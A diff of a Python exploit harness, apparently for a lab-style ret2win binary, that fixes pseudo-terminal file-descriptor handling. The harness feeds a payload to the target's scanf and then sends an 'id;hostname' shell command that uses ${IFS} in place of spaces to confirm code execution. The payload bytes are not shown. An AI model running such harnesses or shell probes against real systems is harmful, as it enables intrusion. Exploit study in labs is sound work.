@@ -42,6 +42,9 @@ def main():
     m, s = pty.openpty()
     set_tty_canonical(s)   # ^D を EOF として使う（raw だと read が 0 を返さない）
     p = subprocess.Popen(argv(BIN), stdin=s, stdout=s, stderr=s, close_fds=True)
+    # 親は slave を持たない。持ち続けると子が死んでも master に EOF/EIO が来ず、
+    # read_for が自分のタイムアウトまで待ってしまう（実測: 子の死後 180 秒 blocked）。
+    os.close(s)
     os.write(m, payload)
     time.sleep(0.1)
     os.write(m, b"\x04")          # payload を scanf に渡す
@@ -52,7 +55,7 @@ def main():
     os.write(m, f"id;hostname;echo${{IFS}}{stage_marker(7)}${{IFS}}OK\n".encode())
     time.sleep(0.4)
     out = read_for(m, 0.6)
-    p.kill(); os.close(m); os.close(s)
+    p.kill(); os.close(m)
 
     body = out.decode(errors="replace")
     # "PWNED_RET2WIN" は win() （C 側）の出力なので台帳の外。段階の判定は台帳の marker で見る。
